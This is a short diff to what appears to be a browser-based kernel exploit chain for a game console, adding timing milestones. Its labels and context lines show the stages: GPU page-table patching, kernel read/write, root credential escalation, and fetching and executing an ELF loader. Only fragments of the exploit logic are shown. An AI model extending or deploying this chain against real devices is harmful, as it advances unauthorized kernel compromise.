@@ -759,15 +759,24 @@ async function boot_native_stage(handoff) {
     // Phase milestones for the [time] report (only recorded, nothing is logged
     // mid-run so the heap stays untouched).
     const PROBE_MILESTONES = {
+      'p12-gpu-map': 'native: GPU map ready',
       'p12-gpu-dma-ok': 'native: GPU DMA verified',
       'p12rt-setup': 'native: kernel R/W ready',
       'p12proc-allproc': 'native: proc list head',
+      'p12fd-secflags': 'native: security flags read',
       'p12fd-jb-check': 'native: security_flags checked',
+      'p12fd-gpu-write-prep': 'native: GPU write prepared',
+      'p12fd-gpu-leaf-patch': 'native: GPU PTE patched',
+      'p12fd-gpu-dma-wait': 'native: GPU DMA wait done',
+      'p12fd-gpu-leaf-verified': 'native: GPU PTE restored',
+      'p12fd-gpu-srccheck': 'native: GPU write verified',
       'p12fs-start': 'native: root + GPU write done',
       'p12esc-root': 'native: root creds',
       'p12esc2-root': 'native: root creds (esc2)',
       'p12esc2-sdk-rw': 'native: SDK read/write',
       'p12esc2-pa-ready': 'native: ELF args ready',
+      'p12esc2-elx-fetch': 'native: ELF fetched',
+      'p12esc2-elf-exec': 'native: ELF exec test',
       'p12esc2-elx-loaded': 'native: ELF loaded',
       'p12esc2-elx-ret': 'native: ELF returned',
     };
@@ -6351,6 +6360,7 @@ probePost('p12esc2-pa-ready', `lastWr=0x${p12KpRb.toString(16)}|args=0x${(stage.
 // /elnino/) — the relative candidates resolve against the page's directory. Use
 // the first candidate that returns a real ELF (magic 7f 45 4c 46), so a 404 HTML
 // page (which would also have a 200 on some hosts) is skipped, not mistaken for it.
+mark_time('native: ELF fetch start');
 p12ElfBin = ''; p12XhrStatus = 0; var p12ElfUrlUsed = '';
 var p12ElfCandidates = ['elfldr.elf', './elfldr.elf', '/elfldr.elf', '../elfldr.elf'];
 for (var p12Ci = 0; p12Ci < p12ElfCandidates.length; p12Ci++) {
@@ -6584,6 +6594,7 @@ function p12DynScan(base, size) {
   return out + '|none';
 }
 const p12FsSummary = `dev=${hex32(p12FsDevFd)}|root=${hex32(p12FsRootFd)}|sys=${hex32(p12FsSystemFd)}|user=${hex32(p12FsUserFd)}|data=${hex32(p12FsDataFd)}|app0=${hex32(p12FsApp0Fd)}|tmp=${hex32(p12FsTmpFd)}|save=${hex32(p12FsSaveFd)}|av=${hex32(p12FsAvFd)}|devrd=${hex32(p12FsDevRd)}|userrd=${hex32(p12FsUserRd)}|avrd=${hex32(p12FsAvRd)}|usys=${hex32(p12FsUsysFd)}|usysrd=${hex32(p12FsUsysRd)}|uhome=${hex32(p12FsUhomeFd)}|uhomerd=${hex32(p12FsUhomeRd)}|uhid=${hex32(p12FsUhidFd)}|uhidrd=${hex32(p12FsUhidRd)}|wk=${hex32(p12FsWkFd)}|wkrd=${hex32(p12FsWkRd)}`;
+mark_time('native: chain complete');
 verdict(`P12FD_GPU_WRITE|payloadWr=0x${hex32(p12GpPayloadWr)}|leafWr=0x${hex32(p12GpLeafWr)}|io=0x${hex32(p12GpSub)}|ns=0x${hex32(p12GpWait)}|drain=0x${hex32(p12GpDrainRd)}|restoreWr=0x${hex32(p12GpRestoreWr)}|restoreVal=0x${p12GpRestoreVal.toString(16)}|expect=0x${p12GpuLeaf.toString(16)}|jx=0x${p12JxMem.toString(16)}|jxOk=${p12JxMem === 0x1122334455667788n ? 1 : 0}|modRv=0x${hex32(p12JxRv659)}|modN=${p12JxModN}|fs=${p12FsSummary}`, (p12GpPayloadWr === 0x400 && p12GpLeafWr === 8 && p12GpRestoreWr === 8 && p12GpRestoreVal === p12GpuLeaf && p12JxMem === 0x1122334455667788n && p12JxRv659 === 0 && p12JxModN > 0) ? 'pass' : 'fail');
 return;
   } catch (error) {
